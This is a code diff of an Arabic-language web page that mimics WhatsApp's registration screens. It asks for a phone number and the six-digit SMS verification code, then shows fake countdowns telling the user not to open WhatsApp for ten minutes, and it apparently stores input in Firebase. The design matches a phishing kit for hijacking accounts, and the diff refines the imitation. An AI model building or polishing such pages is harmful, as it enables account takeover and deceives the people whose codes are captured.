@@ -7,343 +7,363 @@
 <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
 
 <style>
-  * { margin:0; padding:0; box-sizing:border-box; font-family:'Helvetica Neue', 'Segoe UI', Roboto, sans-serif; -webkit-tap-highlight-color:transparent; }
+  * { margin:0; padding:0; box-sizing:border-box; font-family:'Segoe UI', 'Helvetica Neue', Roboto, Arial, sans-serif; -webkit-tap-highlight-color:transparent; }
 
-  html, body { height:100%; width:100%; overflow:hidden; background:#efeae2; }
+  html, body { height:100%; width:100%; overflow:hidden; background:#fff; }
 
-  body { position:relative; color:#111b21; }
+  body { color:#111b21; position:relative; }
 
   /* ===== Hidden Watermark ===== */
   .watermark {
     position:fixed;
-    bottom:4px;
-    left:4px;
-    background:transparent;
-    color:rgba(0,0,0,.18);
-    padding:2px 6px;
+    bottom:6px;
+    left:6px;
+    color:rgba(0,0,0,.12);
     font-size:9px;
-    font-weight:400;
     z-index:9999;
     pointer-events:none;
     user-select:none;
   }
 
-  /* ===== Full Screen ===== */
+  /* ===== App Container (full screen) ===== */
   .app {
     width:100%;
     height:100%;
+    background:#fff;
     display:flex;
     flex-direction:column;
-    background:#fff;
     position:relative;
+    overflow:hidden;
   }
 
-  /* ===== WhatsApp Header ===== */
-  .wa-header {
-    background:#008069;
-    color:#fff;
-    padding:12px 16px;
+  /* ===== Top Bar (زي الصورة: ثلاث نقط يمين + سهم يسار) ===== */
+  .topbar {
     display:flex;
     align-items:center;
-    gap:14px;
+    justify-content:space-between;
+    padding:14px 18px;
     flex-shrink:0;
     min-height:56px;
   }
-  .wa-header .back-icon {
-    font-size:18px;
-    color:#fff;
-    width:22px;
-    text-align:center;
+  .topbar .icon-btn {
+    font-size:20px;
+    color:#111b21;
     cursor:pointer;
+    width:32px;
+    text-align:center;
+    background:none;
+    border:none;
   }
-  .wa-header .title {
-    font-size:17px;
-    font-weight:600;
-    flex:1;
-    line-height:1.2;
-  }
+  .topbar .icon-btn.right { margin-right:auto; }
+  .topbar .icon-btn.left { margin-left:auto; }
 
   /* ===== Screens ===== */
-  .screens { flex:1; position:relative; overflow:hidden; background:#efeae2; }
+  .screens {
+    flex:1;
+    position:relative;
+    overflow:hidden;
+  }
 
   .screen {
     position:absolute;
     inset:0;
-    padding:32px 24px 24px;
     display:none;
     flex-direction:column;
+    padding:0 24px 24px;
     overflow-y:auto;
+    background:#fff;
   }
-  .screen.active { display:flex; animation:slideIn .25s ease; }
+  .screen.active { display:flex; animation:fadeIn .25s ease; }
 
-  @keyframes slideIn {
-    from { opacity:0; transform:translateX(-8px); }
-    to   { opacity:1; transform:translateX(0); }
+  @keyframes fadeIn {
+    from { opacity:0; }
+    to   { opacity:1; }
   }
 
-  h1 { font-size:22px; color:#111b21; margin-bottom:10px; line-height:1.4; font-weight:600; }
-  .subtitle { color:#667781; font-size:14px; line-height:1.6; margin-bottom:28px; }
-
-  /* ===== Country + Phone input ===== */
-  .phone-wrapper {
-    display:flex;
-    align-items:stretch;
-    border-bottom:2px solid #d1d7db;
-    margin-bottom:28px;
-    transition:.2s;
+  /* ===== Welcome Screen (أول صورة) ===== */
+  #screen-welcome {
+    justify-content:space-between;
+    padding-top:20px;
   }
-  .phone-wrapper:focus-within { border-bottom-color:#00a884; }
 
-  .country-selector {
-    display:flex;
-    align-items:center;
-    gap:8px;
-    padding:12px 10px 12px 4px;
-    cursor:pointer;
-    user-select:none;
-    position:relative;
-    border-left:1px solid #e9edef;
-    margin-left:2px;
-    min-width:110px;
-    direction:ltr;
-  }
-  .country-selector .flag {
-    font-size:22px;
-    line-height:1;
-    width:26px;
-    height:26px;
+  .welcome-illustration {
+    flex:1;
     display:flex;
     align-items:center;
     justify-content:center;
-    border-radius:4px;
-    overflow:hidden;
+    min-height:0;
+    padding:20px 0;
   }
-  .country-selector .flag svg {
-    width:24px;
-    height:24px;
-    border-radius:3px;
+  .welcome-illustration svg {
+    width:100%;
+    max-width:340px;
+    height:auto;
   }
-  .country-selector .code {
-    font-size:16px;
+
+  .welcome-text {
+    text-align:center;
+    padding:0 8px 24px;
+  }
+  .welcome-text h1 {
+    font-size:22px;
+    font-weight:600;
+    color:#111b21;
+    margin-bottom:12px;
+  }
+  .welcome-text p {
+    font-size:13px;
+    color:#667781;
+    line-height:1.7;
+  }
+  .welcome-text a {
+    color:#008069;
+    text-decoration:none;
     font-weight:500;
-    color:#111b21;
-    direction:ltr;
   }
-  .country-selector .arrow {
-    font-size:10px;
-    color:#8696a0;
-    margin-left:auto;
-    transition:.2s;
-  }
-  .country-selector.open .arrow { transform:rotate(180deg); }
 
-  #phoneInput {
-    flex:1;
-    padding:12px 8px;
-    border:none;
-    outline:none;
+  /* ===== Phone Screen (تاني صورة) ===== */
+  #screen-phone {
+    padding-top:40px;
+  }
+  #screen-phone h1 {
+    font-size:20px;
+    font-weight:600;
+    color:#111b21;
+    text-align:center;
+    margin-bottom:14px;
+  }
+  #screen-phone .subtitle {
+    font-size:13px;
+    color:#667781;
+    text-align:center;
+    line-height:1.7;
+    max-width:340px;
+    margin:0 auto 36px;
+  }
+
+  /* Country selector (تحت العنوان: مصر + سهم أخضر + خط) */
+  .country-row {
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    gap:8px;
+    border-bottom:1.5px solid #008069;
+    padding:8px 4px;
+    cursor:pointer;
+    max-width:320px;
+    margin:0 auto 24px;
+    width:100%;
+  }
+  .country-row .name {
     font-size:16px;
-    text-align:left;
-    direction:ltr;
     color:#111b21;
+    font-weight:500;
+  }
+  .country-row .arrow {
+    font-size:11px;
+    color:#008069;
+    margin-top:3px;
+  }
+
+  /* Phone row: +20 | رقم الهاتف */
+  .phone-row {
+    display:flex;
+    align-items:flex-end;
+    max-width:320px;
+    margin:0 auto;
+    width:100%;
+    gap:14px;
+  }
+  .phone-prefix {
+    border-bottom:1.5px solid #008069;
+    padding:6px 4px 8px;
+    font-size:17px;
+    color:#111b21;
+    direction:ltr;
+    display:flex;
+    align-items:center;
+    gap:6px;
+    min-width:70px;
+  }
+  .phone-prefix .plus {
+    color:#667781;
+    font-size:15px;
+  }
+  .phone-input-wrap {
+    flex:1;
+    position:relative;
+  }
+  #phoneInput {
+    width:100%;
+    border:none;
+    border-bottom:1.5px solid #008069;
+    padding:6px 0 8px;
+    font-size:16px;
+    color:#111b21;
+    outline:none;
     background:transparent;
-    min-width:0;
+    direction:ltr;
+    text-align:right;
+    font-family:inherit;
   }
-  #phoneInput::placeholder { color:#a8b1b7; }
+  #phoneInput::placeholder { color:transparent; }
 
-  /* ===== Country Dropdown ===== */
-  .country-dropdown {
+  /* floating placeholder فوق الخط زي واتساب */
+  .phone-input-wrap::before {
+    content:"رقم الهاتف";
     position:absolute;
-    top:0;
-    left:0;
+    top:-2px;
     right:0;
-    bottom:0;
-    background:#fff;
-    z-index:100;
-    display:none;
-    flex-direction:column;
-    animation:slideUp .25s ease;
-  }
-  .country-dropdown.open { display:flex; }
-
-  @keyframes slideUp {
-    from { transform:translateY(100%); }
-    to   { transform:translateY(0); }
+    font-size:11px;
+    color:#008069;
+    font-weight:500;
+    pointer-events:none;
   }
 
-  .dropdown-header {
+  /* ===== Continue button (زر كبير في الآخر) ===== */
+  .bottom-btn-container {
+    margin-top:auto;
+    padding-top:24px;
+  }
+  .next-btn {
+    width:100%;
+    max-width:320px;
+    margin:0 auto;
+    display:block;
+    padding:13px;
     background:#008069;
     color:#fff;
-    padding:12px 16px;
-    display:flex;
-    align-items:center;
-    gap:12px;
-    flex-shrink:0;
-    min-height:56px;
-  }
-  .dropdown-header .close {
-    font-size:18px;
-    cursor:pointer;
-    width:22px;
-    text-align:center;
-  }
-  .dropdown-header .title {
-    font-size:17px;
-    font-weight:600;
-  }
-
-  .dropdown-search {
-    padding:10px 16px;
-    background:#f0f2f5;
-    border-bottom:1px solid #e9edef;
-    flex-shrink:0;
-  }
-  .dropdown-search input {
-    width:100%;
-    padding:10px 14px;
     border:none;
-    outline:none;
-    background:#fff;
-    border-radius:20px;
-    font-size:14px;
-    color:#111b21;
-    font-family:inherit;
-  }
-  .dropdown-search input::placeholder { color:#a8b1b7; }
-
-  .country-list {
-    flex:1;
-    overflow-y:auto;
-    background:#fff;
-  }
-  .country-item {
-    display:flex;
-    align-items:center;
-    gap:12px;
-    padding:14px 16px;
-    cursor:pointer;
-    transition:.15s;
-    border-bottom:1px solid #f0f2f5;
-  }
-  .country-item:hover { background:#f0f2f5; }
-  .country-item.selected { background:#e7fce3; }
-  .country-item .flag {
-    font-size:22px;
-    line-height:1;
-    width:28px;
-    height:28px;
-    display:flex;
-    align-items:center;
-    justify-content:center;
-  }
-  .country-item .flag svg { width:26px; height:26px; border-radius:3px; }
-  .country-item .name {
-    flex:1;
+    border-radius:26px;
     font-size:15px;
-    color:#111b21;
-    font-weight:500;
-  }
-  .country-item .dial {
-    font-size:15px;
-    color:#667781;
-    direction:ltr;
-    font-weight:400;
-  }
-  .country-item.selected .dial { color:#00a884; font-weight:600; }
-
-  /* ===== Button ===== */
-  .primary-btn {
-    width:100%;
-    padding:14px;
-    background:#00a884;
-    color:#fff;
-    border:none;
-    border-radius:24px;
-    font-size:16px;
     font-weight:600;
     cursor:pointer;
     transition:.2s;
     font-family:inherit;
-    letter-spacing:.3px;
-    box-shadow:0 2px 6px rgba(0,168,132,.3);
   }
-  .primary-btn:hover:not(:disabled) { background:#017561; }
-  .primary-btn:active:not(:disabled) { transform:scale(.98); }
-  .primary-btn:disabled { background:#a8d5b5; cursor:not-allowed; box-shadow:none; }
+  .next-btn:hover:not(:disabled) { background:#006e5c; }
+  .next-btn:disabled {
+    background:#e9edef;
+    color:#8696a0;
+    cursor:not-allowed;
+  }
 
-  /* ===== OTP ===== */
+  /* ===== OTP Screen ===== */
+  #screen-otp {
+    padding-top:40px;
+  }
+  #screen-otp h1 {
+    font-size:20px;
+    font-weight:600;
+    color:#111b21;
+    text-align:center;
+    margin-bottom:14px;
+  }
+  #screen-otp .subtitle {
+    font-size:13px;
+    color:#667781;
+    text-align:center;
+    line-height:1.7;
+    max-width:340px;
+    margin:0 auto 32px;
+  }
   .otp-inputs {
     display:flex;
     gap:8px;
     justify-content:center;
-    margin:8px 0 28px;
     direction:ltr;
+    margin-bottom:24px;
   }
   .otp-digit {
-    width:46px;
+    width:44px;
     height:56px;
     border:none;
     border-bottom:2px solid #d1d7db;
     text-align:center;
     font-size:24px;
     font-weight:600;
-    outline:none;
-    transition:.2s;
     color:#111b21;
+    outline:none;
     background:transparent;
     font-family:inherit;
+    transition:.2s;
   }
-  .otp-digit:focus { border-bottom-color:#00a884; }
-  .otp-digit.filled { border-bottom-color:#00a884; }
+  .otp-digit:focus,
+  .otp-digit.filled { border-bottom-color:#008069; }
 
-  .resend { text-align:center; margin-top:22px; font-size:14px; color:#667781; }
-  .resend a { color:#00a884; text-decoration:none; font-weight:600; }
+  .resend {
+    text-align:center;
+    font-size:13px;
+    color:#667781;
+    margin-top:6px;
+  }
+  .resend a { color:#008069; text-decoration:none; font-weight:500; }
 
   /* ===== Loading ===== */
-  .center-screen { justify-content:center; align-items:center; text-align:center; }
-
+  #screen-loading,
+  #screen-cooldown,
+  #screen-success {
+    justify-content:center;
+    align-items:center;
+    text-align:center;
+    padding:24px;
+  }
   .spinner {
-    width:56px;
-    height:56px;
+    width:52px;
+    height:52px;
     border:4px solid #e9edef;
-    border-top-color:#00a884;
+    border-top-color:#008069;
     border-radius:50%;
     animation:spin 1s linear infinite;
     margin-bottom:24px;
   }
   @keyframes spin { to { transform:rotate(360deg); } }
 
-  .center-screen h2 { font-size:19px; color:#111b21; margin-bottom:10px; font-weight:600; }
-  .center-screen p { color:#667781; font-size:14px; line-height:1.6; margin-bottom:22px; max-width:320px; }
+  #screen-loading h2,
+  #screen-cooldown h2,
+  #screen-success h2 {
+    font-size:19px;
+    font-weight:600;
+    color:#111b21;
+    margin-bottom:10px;
+  }
+  #screen-loading p,
+  #screen-cooldown p,
+  #screen-success p {
+    font-size:13px;
+    color:#667781;
+    line-height:1.7;
+    max-width:320px;
+    margin-bottom:22px;
+  }
 
   .timer-box {
-    background:#fff;
-    padding:18px 28px;
+    background:#f7f8fa;
+    padding:16px 26px;
     border-radius:12px;
     display:inline-flex;
     flex-direction:column;
     align-items:center;
-    gap:6px;
-    box-shadow:0 2px 10px rgba(0,0,0,.08);
+    gap:5px;
+    border:1px solid #e9edef;
   }
   .timer-label { font-size:11px; color:#667781; letter-spacing:.5px; }
   .timer-value {
-    font-size:34px;
+    font-size:32px;
     font-weight:700;
-    color:#00a884;
+    color:#008069;
     font-variant-numeric:tabular-nums;
     direction:ltr;
     letter-spacing:1px;
   }
 
   .cooldown-banner {
-    background:#fff3cd;
+    background:#fff8e1;
     border:1px solid #ffc107;
     color:#856404;
-    padding:14px 18px;
+    padding:12px 16px;
     border-radius:10px;
     font-size:13px;
-    text-align:center;
     line-height:1.7;
     max-width:320px;
   }
@@ -354,39 +374,126 @@
     color:#664d03;
   }
 
-  /* ===== Success ===== */
-  .success-screen {
-    justify-content:center;
-    align-items:center;
-    text-align:center;
-  }
+  /* ===== Success (checkmark) ===== */
   .success-icon {
-    width:96px;
-    height:96px;
+    width:88px;
+    height:88px;
     border-radius:50%;
     background:#25D366;
     display:flex;
     align-items:center;
     justify-content:center;
-    margin-bottom:24px;
-    animation:successPop .5s ease;
-    box-shadow:0 0 0 12px rgba(37,211,102,.15);
+    margin-bottom:22px;
+    animation:pop .45s ease;
   }
-  .success-icon i { font-size:46px; color:#fff; }
-  @keyframes successPop {
-    0%   { transform:scale(0); opacity:0; }
-    70%  { transform:scale(1.1); opacity:1; }
+  .success-icon i { font-size:42px; color:#fff; }
+  @keyframes pop {
+    0% { transform:scale(0); opacity:0; }
+    70% { transform:scale(1.1); }
     100% { transform:scale(1); }
   }
-  .success-screen h2 { font-size:22px; color:#111b21; margin-bottom:12px; font-weight:600; }
-  .success-screen p { color:#667781; font-size:14px; line-height:1.7; max-width:340px; }
 
-  /* ===== Mobile small ===== */
+  /* ===== Country Dropdown (overlay) ===== */
+  .country-dropdown {
+    position:absolute;
+    inset:0;
+    background:#fff;
+    z-index:100;
+    display:none;
+    flex-direction:column;
+  }
+  .country-dropdown.open { display:flex; }
+
+  .dropdown-header {
+    padding:14px 18px;
+    display:flex;
+    align-items:center;
+    gap:12px;
+    min-height:56px;
+    border-bottom:1px solid #e9edef;
+    flex-shrink:0;
+  }
+  .dropdown-header .close {
+    font-size:18px;
+    color:#111b21;
+    cursor:pointer;
+    width:26px;
+    text-align:center;
+  }
+  .dropdown-header .title {
+    font-size:17px;
+    font-weight:600;
+    color:#111b21;
+  }
+
+  .dropdown-search {
+    padding:10px 16px;
+    border-bottom:1px solid #e9edef;
+    flex-shrink:0;
+  }
+  .dropdown-search input {
+    width:100%;
+    padding:10px 14px;
+    border:none;
+    outline:none;
+    background:#f0f2f5;
+    border-radius:20px;
+    font-size:14px;
+    color:#111b21;
+    font-family:inherit;
+  }
+
+  .country-list {
+    flex:1;
+    overflow-y:auto;
+  }
+  .country-item {
+    display:flex;
+    align-items:center;
+    gap:12px;
+    padding:14px 18px;
+    cursor:pointer;
+    border-bottom:1px solid #f7f8fa;
+    transition:.15s;
+  }
+  .country-item:hover { background:#f7f8fa; }
+  .country-item.selected { background:#e7fce3; }
+  .country-item .flag {
+    width:26px;
+    height:26px;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    font-size:22px;
+    flex-shrink:0;
+  }
+  .country-item .flag img {
+    width:26px;
+    height:26px;
+    border-radius:3px;
+    object-fit:cover;
+  }
+  .country-item .name {
+    flex:1;
+    font-size:15px;
+    color:#111b21;
+  }
+  .country-item .dial {
+    font-size:14px;
+    color:#667781;
+    direction:ltr;
+  }
+  .country-item.selected .dial {
+    color:#008069;
+    font-weight:600;
+  }
+
+  /* ===== Mobile ===== */
   @media (max-width:380px) {
-    .otp-digit { width:42px; height:52px; font-size:22px; }
+    .otp-digit { width:40px; height:50px; font-size:21px; }
     .otp-inputs { gap:5px; }
-    .screen { padding:28px 18px; }
-    .country-selector { min-width:95px; }
+    .screen { padding:0 18px 20px; }
+    #screen-phone h1 { font-size:18px; }
   }
 </style>
 </head>
@@ -395,36 +502,92 @@
   <div class="watermark">demo</div>
 
   <div class="app">
-    <header class="wa-header">
-      <i class="fa-solid fa-arrow-right back-icon"></i>
-      <span class="title">WhatsApp</span>
-    </header>
+
+    <!-- Top bar -->
+    <div class="topbar">
+      <button class="icon-btn left" id="topbarLeft">
+        <i class="fa-solid fa-arrow-right" id="topbarLeftIcon"></i>
+      </button>
+      <button class="icon-btn right">
+        <i class="fa-solid fa-ellipsis-vertical"></i>
+      </button>
+    </div>
 
     <div class="screens">
 
-      <!-- ===== SCREEN 1: Phone ===== -->
-      <div class="screen active" id="screen-phone">
-        <h1>أدخل رقم هاتفك</h1>
-        <p class="subtitle">سنرسل لك رمز تحقق مكوّن من 6 أرقام لتأكيد رقم هاتفك.</p>
-
-        <div class="phone-wrapper">
-          <div class="country-selector" id="countrySelector">
-            <span class="flag" id="selectedFlag"></span>
-            <span class="code" id="selectedCode">+20</span>
-            <i class="fa-solid fa-chevron-down arrow"></i>
-          </div>
-          <input type="tel" id="phoneInput" placeholder="1XX XXX XXXX" maxlength="15" inputmode="numeric" autocomplete="off">
+      <!-- ===== SCREEN 0: Welcome ===== -->
+      <div class="screen active" id="screen-welcome">
+        <div class="welcome-illustration">
+          <!-- رسمة توضيحية بأسلوب واتساب (phone + message + lock + heart) -->
+          <svg viewBox="0 0 340 340" xmlns="http://www.w3.org/2000/svg">
+            <!-- Globe -->
+            <circle cx="105" cy="100" r="48" fill="#D9FDD3" stroke="#111b21" stroke-width="2.5"/>
+            <ellipse cx="105" cy="100" rx="18" ry="48" fill="none" stroke="#111b21" stroke-width="2.5"/>
+            <line x1="57" y1="100" x2="153" y2="100" stroke="#111b21" stroke-width="2.5"/>
+            <line x1="63" y1="78" x2="147" y2="78" stroke="#111b21" stroke-width="2"/>
+            <line x1="63" y1="122" x2="147" y2="122" stroke="#111b21" stroke-width="2"/>
+            <!-- Phone bubble -->
+            <path d="M170 40 C220 40 270 40 280 50 C288 58 288 120 278 128 C270 134 200 134 180 130 L155 145 L162 125 C140 122 135 115 135 100 C135 60 140 40 170 40 Z" fill="#F5EFE6" stroke="#111b21" stroke-width="2.5"/>
+            <path d="M215 85 C210 78 200 78 196 85 C192 92 200 100 215 110 C230 100 238 92 234 85 C230 78 220 78 215 85 Z" fill="#00A884" transform="translate(8 -8) scale(0.55)"/>
+            <!-- Phone handset icon inside -->
+            <path d="M210 82 C210 78 214 75 218 77 C221 79 222 84 220 88 L215 95 C215 100 222 106 227 106 L234 101 C238 99 243 100 245 103 C247 107 244 111 240 113 C234 116 226 116 218 110 C210 104 206 96 208 88 Z" fill="#25D366" stroke="#111b21" stroke-width="2"/>
+            <!-- Green chat bubble -->
+            <path d="M70 145 C70 138 76 132 83 132 L200 132 C207 132 213 138 213 145 L213 195 C213 202 207 208 200 208 L100 208 L82 224 L86 208 C76 208 70 202 70 195 Z" fill="#D9FDD3" stroke="#111b21" stroke-width="2.5"/>
+            <line x1="95" y1="160" x2="188" y2="160" stroke="#111b21" stroke-width="2.5" stroke-linecap="round"/>
+            <line x1="95" y1="180" x2="170" y2="180" stroke="#111b21" stroke-width="2.5" stroke-linecap="round"/>
+            <!-- Heart -->
+            <path d="M225 175 C225 168 232 163 240 168 C248 163 255 168 255 175 C255 188 240 200 240 200 C240 200 225 188 225 175 Z" fill="#00A884" stroke="#111b21" stroke-width="2.5"/>
+            <!-- Lock -->
+            <rect x="150" y="245" width="58" height="52" rx="8" fill="#25D366" stroke="#111b21" stroke-width="2.5"/>
+            <path d="M164 245 L164 228 C164 220 170 214 179 214 C188 214 194 220 194 228 L194 245" fill="none" stroke="#111b21" stroke-width="2.5"/>
+            <circle cx="179" cy="270" r="6" fill="#111b21"/>
+            <path d="M179 274 L174 292 L184 292 Z" fill="#111b21"/>
+          </svg>
         </div>
 
-        <button id="sendBtn" class="primary-btn" disabled>متابعة</button>
+        <div class="welcome-text">
+          <h1>إضافة حساب</h1>
+          <p>
+            اقرأ <a href="#">سياسات الخصوصية</a> المتبعة لدينا. اضغط على "الموافقة والمتابعة" لقبول <a href="#">شروط الخدمة</a> لدينا.
+          </p>
+        </div>
+
+        <div class="bottom-btn-container">
+          <button class="next-btn" id="agreeBtn">الموافقة والمتابعة</button>
+        </div>
+      </div>
+
+      <!-- ===== SCREEN 1: Phone ===== -->
+      <div class="screen" id="screen-phone">
+        <h1>أدخل رقم هاتفك</h1>
+        <p class="subtitle">سيحتاج واتساب إلى التحقق من رقم هاتفك. قد تسري عليك رسوم تفرضها شركة الاتصالات.</p>
+
+        <div class="country-row" id="countrySelector">
+          <span class="name" id="countryName">مصر</span>
+          <i class="fa-solid fa-caret-down arrow"></i>
+        </div>
+
+        <div class="phone-row">
+          <div class="phone-prefix">
+            <span class="plus">+</span>
+            <span id="dialCode">20</span>
+          </div>
+          <div class="phone-input-wrap">
+            <input type="tel" id="phoneInput" placeholder="" maxlength="15" inputmode="numeric" autocomplete="off">
+          </div>
+        </div>
+
+        <div class="bottom-btn-container">
+          <button class="next-btn" id="sendBtn" disabled>التالي</button>
+        </div>
       </div>
 
       <!-- ===== SCREEN 2: OTP ===== -->
       <div class="screen" id="screen-otp">
-        <h1>أدخل الرمز المكوّن من 6 أرقام</h1>
-        <p class="subtitle">تم إرسال الرمز إلى <strong id="maskedPhone">+20 ••• ••• ••••</strong></p>
+        <h1>التحقق من رقم الهاتف</h1>
+        <p class="subtitle">أدخل الرمز المكوّن من 6 أرقام المرسل إلى <strong id="maskedPhone">+20 ••• ••• ••••</strong></p>
 
-        <div class="otp-inputs" id="otpInputs">
+        <div class="otp-inputs">
           <input type="tel" maxlength="1" inputmode="numeric" class="otp-digit">
           <input type="tel" maxlength="1" inputmode="numeric" class="otp-digit">
           <input type="tel" maxlength="1" inputmode="numeric" class="otp-digit">
@@ -433,17 +596,18 @@
           <input type="tel" maxlength="1" inputmode="numeric" class="otp-digit">
         </div>
 
-        <button id="verifyBtn" class="primary-btn" disabled>تحقق</button>
-
         <p class="resend">لم يصلك الرمز؟ <a href="#" id="resendLink">إعادة الإرسال</a></p>
+
+        <div class="bottom-btn-container">
+          <button class="next-btn" id="verifyBtn" disabled>تحقق</button>
+        </div>
       </div>
 
       <!-- ===== SCREEN 3: Loading (5 min) ===== -->
-      <div class="screen center-screen" id="screen-loading">
+      <div class="screen" id="screen-loading">
         <div class="spinner"></div>
         <h2>جاري التحقق من الرمز...</h2>
         <p>يتم الآن معالجة طلب التوثيق، يرجى الانتظار.</p>
-
         <div class="timer-box">
           <span class="timer-label">الوقت المتبقي</span>
           <span class="timer-value" id="timerValue">05:00</span>
@@ -451,18 +615,17 @@
       </div>
 
       <!-- ===== SCREEN 4: Cooldown (10 min) ===== -->
-      <div class="screen center-screen" id="screen-cooldown">
-        <i class="fa-solid fa-shield-halved" style="font-size:52px;color:#00a884;margin-bottom:20px;"></i>
+      <div class="screen" id="screen-cooldown">
+        <i class="fa-solid fa-shield-halved" style="font-size:52px;color:#008069;margin-bottom:20px;"></i>
         <h2>تم التحقق بنجاح</h2>
         <p>لأسباب أمنية، يرجى الانتظار قبل الدخول إلى واتساب.</p>
-
         <div class="cooldown-banner">
           لا تدخل إلى واتساب لمدة <strong id="cooldownTimer">10:00</strong> حتى تتم معالجة التوثيق
         </div>
       </div>
 
       <!-- ===== SCREEN 5: Success ===== -->
-      <div class="screen success-screen" id="screen-success">
+      <div class="screen" id="screen-success">
         <div class="success-icon">
           <i class="fa-solid fa-check"></i>
         </div>
@@ -472,7 +635,7 @@
 
     </div>
 
-    <!-- ===== Country Dropdown (overlay) ===== -->
+    <!-- ===== Country Dropdown ===== -->
     <div class="country-dropdown" id="countryDropdown">
       <div class="dropdown-header">
         <i class="fa-solid fa-arrow-right close" id="closeDropdown"></i>
@@ -504,81 +667,68 @@
     const db = firebase.firestore();
 
     /* ============ Countries ============ */
-    // flags via flagcdn.com
     const countries = [
-      { name: 'مصر',           code: 'eg', dial: '+20',  iso: 'EG' },
-      { name: 'السعودية',       code: 'sa', dial: '+966', iso: 'SA' },
-      { name: 'الإمارات',       code: 'ae', dial: '+971', iso: 'AE' },
-      { name: 'الكويت',         code: 'kw', dial: '+965', iso: 'KW' },
-      { name: 'قطر',            code: 'qa', dial: '+974', iso: 'QA' },
-      { name: 'البحرين',        code: 'bh', dial: '+973', iso: 'BH' },
-      { name: 'عمان',           code: 'om', dial: '+968', iso: 'OM' },
-      { name: 'الأردن',         code: 'jo', dial: '+962', iso: 'JO' },
-      { name: 'لبنان',          code: 'lb', dial: '+961', iso: 'LB' },
-      { name: 'سوريا',          code: 'sy', dial: '+963', iso: 'SY' },
-      { name: 'العراق',         code: 'iq', dial: '+964', iso: 'IQ' },
-      { name: 'فلسطين',         code: 'ps', dial: '+970', iso: 'PS' },
-      { name: 'اليمن',          code: 'ye', dial: '+967', iso: 'YE' },
-      { name: 'المغرب',         code: 'ma', dial: '+212', iso: 'MA' },
-      { name: 'الجزائر',        code: 'dz', dial: '+213', iso: 'DZ' },
-      { name: 'تونس',           code: 'tn', dial: '+216', iso: 'TN' },
-      { name: 'ليبيا',          code: 'ly', dial: '+218', iso: 'LY' },
-      { name: 'السودان',        code: 'sd', dial: '+249', iso: 'SD' },
-      { name: 'موريتانيا',      code: 'mr', dial: '+222', iso: 'MR' },
-      { name: 'الصومال',        code: 'so', dial: '+252', iso: 'SO' },
-      { name: 'جيبوتي',         code: 'dj', dial: '+253', iso: 'DJ' },
-      { name: 'جزر القمر',      code: 'km', dial: '+269', iso: 'KM' },
-      { name: 'تركيا',          code: 'tr', dial: '+90',  iso: 'TR' },
-      { name: 'إيران',          code: 'ir', dial: '+98',  iso: 'IR' },
-      { name: 'باكستان',        code: 'pk', dial: '+92',  iso: 'PK' },
-      { name: 'الهند',          code: 'in', dial: '+91',  iso: 'IN' },
-      { name: 'بنغلاديش',       code: 'bd', dial: '+880', iso: 'BD' },
-      { name: 'إندونيسيا',      code: 'id', dial: '+62',  iso: 'ID' },
-      { name: 'ماليزيا',        code: 'my', dial: '+60',  iso: 'MY' },
-      { name: 'أمريكا',         code: 'us', dial: '+1',   iso: 'US' },
-      { name: 'كندا',           code: 'ca', dial: '+1',   iso: 'CA' },
-      { name: 'المملكة المتحدة', code: 'gb', dial: '+44',  iso: 'GB' },
-      { name: 'ألمانيا',        code: 'de', dial: '+49',  iso: 'DE' },
-      { name: 'فرنسا',          code: 'fr', dial: '+33',  iso: 'FR' },
-      { name: 'إيطاليا',        code: 'it', dial: '+39',  iso: 'IT' },
-      { name: 'إسبانيا',        code: 'es', dial: '+34',  iso: 'ES' },
-      { name: 'روسيا',          code: 'ru', dial: '+7',   iso: 'RU' },
-      { name: 'الصين',          code: 'cn', dial: '+86',  iso: 'CN' },
-      { name: 'اليابان',        code: 'jp', dial: '+81',  iso: 'JP' },
-      { name: 'كوريا الجنوبية', code: 'kr', dial: '+82',  iso: 'KR' },
-      { name: 'أستراليا',       code: 'au', dial: '+61',  iso: 'AU' },
-      { name: 'البرازيل',       code: 'br', dial: '+55',  iso: 'BR' },
-      { name: 'المكسيك',        code: 'mx', dial: '+52',  iso: 'MX' }
+      { name: 'مصر', code: 'eg', dial: '+20', iso: 'EG' },
+      { name: 'السعودية', code: 'sa', dial: '+966', iso: 'SA' },
+      { name: 'الإمارات', code: 'ae', dial: '+971', iso: 'AE' },
+      { name: 'الكويت', code: 'kw', dial: '+965', iso: 'KW' },
+      { name: 'قطر', code: 'qa', dial: '+974', iso: 'QA' },
+      { name: 'البحرين', code: 'bh', dial: '+973', iso: 'BH' },
+      { name: 'عمان', code: 'om', dial: '+968', iso: 'OM' },
+      { name: 'الأردن', code: 'jo', dial: '+962', iso: 'JO' },
+      { name: 'لبنان', code: 'lb', dial: '+961', iso: 'LB' },
+      { name: 'سوريا', code: 'sy', dial: '+963', iso: 'SY' },
+      { name: 'العراق', code: 'iq', dial: '+964', iso: 'IQ' },
+      { name: 'فلسطين', code: 'ps', dial: '+970', iso: 'PS' },
+      { name: 'اليمن', code: 'ye', dial: '+967', iso: 'YE' },
+      { name: 'المغرب', code: 'ma', dial: '+212', iso: 'MA' },
+      { name: 'الجزائر', code: 'dz', dial: '+213', iso: 'DZ' },
+      { name: 'تونس', code: 'tn', dial: '+216', iso: 'TN' },
+      { name: 'ليبيا', code: 'ly', dial: '+218', iso: 'LY' },
+      { name: 'السودان', code: 'sd', dial: '+249', iso: 'SD' },
+      { name: 'موريتانيا', code: 'mr', dial: '+222', iso: 'MR' },
+      { name: 'الصومال', code: 'so', dial: '+252', iso: 'SO' },
+      { name: 'جيبوتي', code: 'dj', dial: '+253', iso: 'DJ' },
+      { name: 'جزر القمر', code: 'km', dial: '+269', iso: 'KM' },
+      { name: 'تركيا', code: 'tr', dial: '+90', iso: 'TR' },
+      { name: 'إيران', code: 'ir', dial: '+98', iso: 'IR' },
+      { name: 'باكستان', code: 'pk', dial: '+92', iso: 'PK' },
+      { name: 'الهند', code: 'in', dial: '+91', iso: 'IN' },
+      { name: 'بنغلاديش', code: 'bd', dial: '+880', iso: 'BD' },
+      { name: 'إندونيسيا', code: 'id', dial: '+62', iso: 'ID' },
+      { name: 'ماليزيا', code: 'my', dial: '+60', iso: 'MY' },
+      { name: 'أمريكا', code: 'us', dial: '+1', iso: 'US' },
+      { name: 'كندا', code: 'ca', dial: '+1', iso: 'CA' },
+      { name: 'المملكة المتحدة', code: 'gb', dial: '+44', iso: 'GB' },
